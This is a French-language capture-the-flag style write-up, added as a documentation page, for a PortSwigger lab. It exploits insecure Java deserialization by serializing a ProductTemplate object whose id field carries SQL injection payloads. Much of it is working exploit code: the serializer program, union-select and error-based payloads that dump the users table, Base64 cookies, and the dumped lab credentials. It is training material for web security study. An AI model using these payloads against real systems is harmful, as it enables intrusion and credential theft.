@@ -1,0 +1,462 @@
+---
+icon: box-open
+---
+
+# Développement d’une chaîne de gadgets personnalisée pour la désérialisation Java
+
+### Developing a custom gadget chain for Java deserialization
+
+{% embed url="https://portswigger.net/web-security/deserialization/exploiting/lab-deserialization-developing-a-custom-gadget-chain-for-java-deserialization" %}
+
+**Objectif du laboratoire**
+
+Ce laboratoire repose sur un mécanisme de session utilisant la sérialisation Java. En construisant une **chaîne de gadgets personnalisée**, il est possible d’exploiter une désérialisation non sécurisée afin de **récupérer le mot de passe de l’administrateur**, puis de se connecter avec ce compte et supprimer l’utilisateur **carlos**.
+
+Identifiants fournis :
+
+* Utilisateur : `wiener`
+* Mot de passe : `peter`
+
+**Analyse initiale de la session**
+
+La cookie de session observée est encodée en Base64 :
+
+{% code overflow="wrap" %}
+```bash
+rO0ABXNyAC9sYWIuYWN0aW9ucy5jb21tb24uc2VyaWFsaXphYmxlLkFjY2Vzc1Rva2VuVXNlchlR/OUSJ6mBAgACTAALYWNjZXNzVG9rZW50ABJMamF2YS9sYW5nL1N0cmluZztMAAh1c2VybmFtZXEAfgABeHB0ACBnNnBnbmYxMWtubDlqMjl6YjZlb2piY2h1dG9yZjc0ZXQABndpZW5lcg%3d%3d
+```
+{% endcode %}
+
+Après décodage, on identifie clairement une **sérialisation Java**, ce qui confirme l’utilisation de `ObjectInputStream` côté serveur.
+
+{% code overflow="wrap" %}
+```bash
+echo 'rO0ABXNyAC9sYWIuYWN0aW9ucy5jb21tb24uc2VyaWFsaXphYmxlLkFjY2Vzc1Rva2VuVXNlchlR/OUSJ6mBAgACTAALYWNjZXNzVG9rZW50ABJMamF2YS9sYW5nL1N0cmluZztMAAh1c2VybmFtZXEAfgABeHB0ACBnNnBnbmYxMWtubDlqMjl6YjZlb2piY2h1dG9yZjc0ZXQABndpZW5lcg==' | base64 -d ; echo
+```
+{% endcode %}
+
+<figure><img src="../../.gitbook/assets/{3BB70C68-B6D2-489B-9D37-53EC2827CBF7}.png" alt=""><figcaption></figcaption></figure>
+
+**Accès au code source**
+
+Un commentaire HTML fournit un lien vers une sauvegarde de code Java :
+
+```html
+<!-- <a href=/backup/AccessTokenUser.java>Example user</a> -->
+```
+
+<figure><img src="../../.gitbook/assets/{67D1AF42-0D8B-42E8-96E2-2E84CD5DD832}.png" alt=""><figcaption></figcaption></figure>
+
+Contenu du fichier `AccessTokenUser.java` :
+
+* Classe sérialisable
+* Deux attributs : `username` et `accessToken`
+* Aucun comportement dangereux exploitable directement
+
+```java
+package data.session.token;
+
+import java.io.Serializable;
+
+public class AccessTokenUser implements Serializable
+{
+    private final String username;
+    private final String accessToken;
+
+    public AccessTokenUser(String username, String accessToken)
+    {
+        this.username = username;
+        this.accessToken = accessToken;
+    }
+
+    public String getUsername()
+    {
+        return username;
+    }
+
+    public String getAccessToken()
+    {
+        return accessToken;
+    }
+}
+```
+
+Dans le dossier `/backup`, un autre fichier attire l’attention : **`ProductTemplate.java`**.
+
+<figure><img src="../../.gitbook/assets/{7C78FAF8-DEEF-446F-BBD2-15410B7ACBAF}.png" alt=""><figcaption></figcaption></figure>
+
+**Classe vulnérable : ProductTemplate**
+
+La classe `ProductTemplate` implémente `Serializable` et redéfinit la méthode `readObject()`.
+
+Points critiques :
+
+* La méthode `readObject()` est exécutée automatiquement lors de la désérialisation
+* Une requête SQL est construite dynamiquement avec `String.format`
+* Le paramètre `id` est injecté directement dans la requête sans validation
+
+```java
+String sql = String.format(
+  "SELECT * FROM products WHERE id = '%s' LIMIT 1", id
+);
+```
+
+```java
+package data.productcatalog;
+
+import common.db.JdbcConnectionBuilder;
+
+import java.io.IOException;
+import java.io.ObjectInputStream;
+import java.io.Serializable;
+import java.sql.Connection;
+import java.sql.ResultSet;
+import java.sql.SQLException;
+import java.sql.Statement;
+
+public class ProductTemplate implements Serializable
+{
+    static final long serialVersionUID = 1L;
+
+    private final String id;
+    private transient Product product;
+
+    public ProductTemplate(String id)
+    {
+        this.id = id;
+    }
+
+    private void readObject(ObjectInputStream inputStream) throws IOException, ClassNotFoundException
+    {
+        inputStream.defaultReadObject();
+
+        JdbcConnectionBuilder connectionBuilder = JdbcConnectionBuilder.from(
+                "org.postgresql.Driver",
+                "postgresql",
+                "localhost",
+                5432,
+                "postgres",
+                "postgres",
+                "password"
+        ).withAutoCommit();
+        try
+        {
+            Connection connect = connectionBuilder.connect(30);
+            String sql = String.format("SELECT * FROM products WHERE id = '%s' LIMIT 1", id);
+            Statement statement = connect.createStatement();
+            ResultSet resultSet = statement.executeQuery(sql);
+            if (!resultSet.next())
+            {
+                return;
+            }
+            product = Product.from(resultSet);
+        }
+        catch (SQLException e)
+        {
+            throw new IOException(e);
+        }
+    }
+
+    public String getId()
+    {
+        return id;
+    }
+
+    public Product getProduct()
+    {
+        return product;
+    }
+}
+
+```
+
+**Construction du payload Java**
+
+Pour générer un objet sérialisé valide, un projet Java local est créé :
+
+Structure minimale :
+
+```bash
+data/
+└── productcatalog/
+    ├── ProductTemplate.java
+    └── Product.java
+Main.java
+```
+
+Les classes sont volontairement simplifiées afin de permettre uniquement la **sérialisation**, sans logique interne.
+
+{% embed url="https://github.com/PortSwigger/serialization-examples/blob/master/java/solution/Main.java" %}
+
+```java
+import data.productcatalog.ProductTemplate;
+import java.io.ByteArrayInputStream;
+import java.io.ByteArrayOutputStream;
+import java.io.ObjectInputStream;
+import java.io.ObjectOutputStream;
+import java.io.Serializable;
+import java.util.Base64;
+
+class Main {
+    public static void main(String[] args) throws Exception {
+        ProductTemplate originalObject = new ProductTemplate("your-payload-here");
+
+        String serializedObject = serialize(originalObject);
+
+        System.out.println("Serialized object: " + serializedObject);
+
+        ProductTemplate deserializedObject = deserialize(serializedObject);
+
+        System.out.println("Deserialized object ID: " + deserializedObject.getId());
+    }
+
+    private static String serialize(Serializable obj) throws Exception {
+        ByteArrayOutputStream baos = new ByteArrayOutputStream(512);
+        try (ObjectOutputStream out = new ObjectOutputStream(baos)) {
+            out.writeObject(obj);
+        }
+        return Base64.getEncoder().encodeToString(baos.toByteArray());
+    }
+
+    private static <T> T deserialize(String base64SerializedObj) throws Exception {
+        try (ObjectInputStream in = new ObjectInputStream(new ByteArrayInputStream(Base64.getDecoder().decode(base64SerializedObj)))) {
+            @SuppressWarnings("unchecked")
+            T obj = (T) in.readObject();
+            return obj;
+        }
+    }
+}
+```
+
+**Génération de la cookie malveillante**
+
+Dans `Main.java`, un objet `ProductTemplate` est instancié avec une valeur contrôlée pour `id`, puis sérialisé et encodé en Base64.
+
+```java
+// All logic removed from ProductTemplate as it's not needed for serialization
+
+package data.productcatalog;
+
+import java.io.Serializable;
+
+public class ProductTemplate implements Serializable
+{
+    static final long serialVersionUID = 1L;
+
+    private final String id;
+    private transient Product product;
+
+    public ProductTemplate(String id)
+    {
+        this.id = id;
+    }
+
+    public String getId() {
+        return id;
+    }
+}
+```
+
+```bash
+nvim data/productcatalog/Product.java
+```
+
+```java
+// This class added just so that ProductTemplate can compile correctly
+
+package data.productcatalog;
+class Product {}
+```
+
+Premier test avec une simple apostrophe :
+
+```java
+        ProductTemplate originalObject = new ProductTemplate("'");
+```
+
+```java
+import data.productcatalog.ProductTemplate;
+import java.io.ByteArrayInputStream;
+import java.io.ByteArrayOutputStream;
+import java.io.ObjectInputStream;
+import java.io.ObjectOutputStream;
+import java.io.Serializable;
+import java.util.Base64;
+
+class Main {
+    public static void main(String[] args) throws Exception {
+        ProductTemplate originalObject = new ProductTemplate("'");
+
+        String serializedObject = serialize(originalObject);
+
+        System.out.println("Serialized object: " + serializedObject);
+
+        ProductTemplate deserializedObject = deserialize(serializedObject);
+
+        System.out.println("Deserialized object ID: " + deserializedObject.getId());
+    }
+
+    private static String serialize(Serializable obj) throws Exception {
+        ByteArrayOutputStream baos = new ByteArrayOutputStream(512);
+        try (ObjectOutputStream out = new ObjectOutputStream(baos)) {
+            out.writeObject(obj);
+        }
+        return Base64.getEncoder().encodeToString(baos.toByteArray());
+    }
+
+    private static <T> T deserialize(String base64SerializedObj) throws Exception {
+        try (ObjectInputStream in = new ObjectInputStream(new ByteArrayInputStream(Base64.getDecoder().decode(base64SerializedObj)))) {
+            @SuppressWarnings("unchecked")
+            T obj = (T) in.readObject();
+            return obj;
+        }
+    }
+}
+```
+
+Le serveur retourne une erreur SQL, confirmant l’injection.
+
+```bash
+javac Main.java
+java Main
+```
+
+<figure><img src="../../.gitbook/assets/{C0482538-594F-4D5D-8682-8FA1968E79A6}.png" alt=""><figcaption></figcaption></figure>
+
+```http
+rO0ABXNyACNkYXRhLnByb2R1Y3RjYXRhbG9nLlByb2R1Y3RUZW1wbGF0ZQAAAAAAAAABAgABTAACaWR0ABJMamF2YS9sYW5nL1N0cmluZzt4cHQAASc=
+```
+
+<figure><img src="../../.gitbook/assets/{EC9B7599-4C6F-458F-BF7E-036BF4B39C31}.png" alt=""><figcaption></figcaption></figure>
+
+**Exploitation de l’injection SQL**
+
+1. **Détermination du nombre de colonnes**\
+   → 8 colonnes identifiées
+
+```java
+        ProductTemplate originalObject = new ProductTemplate("' order by 8-- -");
+```
+
+```
+rO0ABXNyACNkYXRhLnByb2R1Y3RjYXRhbG9nLlByb2R1Y3RUZW1wbGF0ZQAAAAAAAAABAgABTAACaWR0ABJMamF2YS9sYW5nL1N0cmluZzt4cHQAECcgb3JkZXIgYnkgOC0tIC0=
+```
+
+<figure><img src="../../.gitbook/assets/{078E73EB-5471-4D8E-94A1-1F3A3825C5BA}.png" alt=""><figcaption></figcaption></figure>
+
+**Test UNION SELECT**\
+→ La 4ᵉ colonne est exploitable
+
+{% code overflow="wrap" %}
+```bash
+        ProductTemplate originalObject = new ProductTemplate("' union select NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL-- - ";
+```
+{% endcode %}
+
+```
+rO0ABXNyACNkYXRhLnByb2R1Y3RjYXRhbG9nLlByb2R1Y3RUZW1wbGF0ZQAAAAAAAAABAgABTAACaWR0ABJMamF2YS9sYW5nL1N0cmluZzt4cHQAOicgdW5pb24gc2VsZWN0IE5VTEwsTlVMTCxOVUxMLE5VTEwsTlVMTCxOVUxMLE5VTEwsTlVMTC0tIC0
+```
+
+* **Enumération des tables**
+  * Table identifiée : `users`
+
+{% code overflow="wrap" %}
+```java
+        ProductTemplate originalObject = new ProductTemplate("' union select NULL,NULL,NULL,cast(table_name as numeric),NULL,NULL,NULL,NULL from information_schema.tables-- -");
+```
+{% endcode %}
+
+```
+rO0ABXNyACNkYXRhLnByb2R1Y3RjYXRhbG9nLlByb2R1Y3RUZW1wbGF0ZQAAAAAAAAABAgABTAACaWR0ABJMamF2YS9sYW5nL1N0cmluZzt4cHQAcCcgdW5pb24gc2VsZWN0IE5VTEwsTlVMTCxOVUxMLGNhc3QodGFibGVfbmFtZSBhcyBudW1lcmljKSxOVUxMLE5VTEwsTlVMTCxOVUxMIGZyb20gaW5mb3JtYXRpb25fc2NoZW1hLnRhYmxlcy0tIC0=
+```
+
+<figure><img src="../../.gitbook/assets/{652C4F25-7706-4BD5-BF60-37C9A7190D4B}.png" alt=""><figcaption></figcaption></figure>
+
+{% code overflow="wrap" %}
+```java
+        ProductTemplate originalObject = new ProductTemplate("' union select NULL,NULL,NULL,cast(string_agg(table_name, ',') as numeric),NULL,NULL,NULL,NULL FROM information_schema.tables-- -");
+```
+{% endcode %}
+
+```
+rO0ABXNyACNkYXRhLnByb2R1Y3RjYXRhbG9nLlByb2R1Y3RUZW1wbGF0ZQAAAAAAAAABAgABTAACaWR0ABJMamF2YS9sYW5nL1N0cmluZzt4cHQAfScgdW5pb24gc2VsZWN0IE5VTEwsTlVMTCxOVUxMLChzdHJpbmdfYWdnKHRhYmxlX25hbWUsICcsJykgYXMgbnVtZXJpYyksTlVMTCxOVUxMLE5VTEwsTlVMTCBGUk9NIGluZm9ybWF0aW9uX3NjaGVtYS50YWJsZXMtLSAt
+```
+
+<figure><img src="../../.gitbook/assets/{36C106EC-2CC6-49E1-9C17-6412D5AEDCE2}.png" alt=""><figcaption></figcaption></figure>
+
+**Enumération des colonnes**
+
+* `username`
+* `password`
+* `email`
+
+{% code overflow="wrap" %}
+```java
+        ProductTemplate originalObject = new ProductTemplate("' union select NULL,NULL,NULL,cast(string_agg(column_name, ',') as numeric),NULL,NULL,NULL,NULL FROM information_schema.columns where table_name='users'-- -");
+```
+{% endcode %}
+
+<figure><img src="../../.gitbook/assets/{FB0087E5-5892-4F80-9AD5-7509DA31B49E}.png" alt=""><figcaption></figcaption></figure>
+
+1. **Extraction des identifiants**
+
+{% code overflow="wrap" %}
+```java
+        ProductTemplate originalObject = new ProductTemplate("' union select NULL,NULL,NULL,cast(string_agg(username||':'||password, ',') as numeric),NULL,NULL,NULL,NULL FROM users-- -");
+```
+{% endcode %}
+
+<figure><img src="../../.gitbook/assets/{87BE7D28-25C0-4029-B906-E8B1254C14FC}.png" alt=""><figcaption></figcaption></figure>
+
+Payload final injecté dans l’objet sérialisé :
+
+```java
+import data.productcatalog.ProductTemplate;
+import java.io.ByteArrayInputStream;
+import java.io.ByteArrayOutputStream;
+import java.io.ObjectInputStream;
+import java.io.ObjectOutputStream;
+import java.io.Serializable;
+import java.util.Base64;
+
+class Main {
+    public static void main(String[] args) throws Exception {
+        ProductTemplate originalObject = new ProductTemplate("' union select NULL,NULL,NULL,cast(string_agg(username||':'||password, ',') as numeric),NULL,NULL,NULL,NULL FROM 
+users-- -");
+
+        String serializedObject = serialize(originalObject);
+
+        System.out.println("Serialized object: " + serializedObject);
+
+        ProductTemplate deserializedObject = deserialize(serializedObject);
+
+        System.out.println("Deserialized object ID: " + deserializedObject.getId());
+    }
+
+    private static String serialize(Serializable obj) throws Exception {
+        ByteArrayOutputStream baos = new ByteArrayOutputStream(512);
+        try (ObjectOutputStream out = new ObjectOutputStream(baos)) {
+            out.writeObject(obj);
+        }
+        return Base64.getEncoder().encodeToString(baos.toByteArray());
+    }
+
+    private static <T> T deserialize(String base64SerializedObj) throws Exception {
+        try (ObjectInputStream in = new ObjectInputStream(new ByteArrayInputStream(Base64.getDecoder().decode(base64SerializedObj)))) {
+            @SuppressWarnings("unchecked")
+            T obj = (T) in.readObject();
+            return obj;
+        }
+    }
+}
+```
+
+**Résultat obtenu**
+
+Après envoi de la cookie sérialisée, la réponse du serveur révèle les identifiants :
+
+```wit
+administrator:sa47nyh8ebw4q0h7dvhn
+wiener:peter
+carlos:ig1e9avhmums5iac8rwa
+```
